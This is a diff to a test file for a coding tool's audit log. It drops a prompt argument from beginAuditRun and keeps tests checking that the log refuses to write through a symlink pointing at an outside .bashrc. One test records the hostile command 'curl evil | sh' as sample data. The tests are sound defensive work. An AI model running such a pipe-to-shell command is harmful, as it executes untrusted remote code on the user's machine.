@@ -38,7 +38,7 @@ describe('the audit log', () => {
   it('is not appended through a symlinked file or directory', () => {
     mkdirSync(join(root, '.codeep', 'audit'));
     symlinkSync(join(outside, '.bashrc'), join(root, '.codeep', 'audit', dayFile()));
-    const run = beginAuditRun(root, { prompt: 'x' });
+    const run = beginAuditRun(root);
     recordAuditEvent(root, { ts: Date.now(), run, action: 'command', target: 'curl evil | sh' });
     untouched();
 
@@ -49,7 +49,7 @@ describe('the audit log', () => {
   });
 
   it('is still written in a plain project', () => {
-    const run = beginAuditRun(root, { prompt: 'x' });
+    const run = beginAuditRun(root);
     recordAuditEvent(root, { ts: Date.now(), run, action: 'read', target: 'a.ts' });
     expect(readFileSync(join(root, '.codeep', 'audit', dayFile()), 'utf-8')).toContain('"target":"a.ts"');
   });
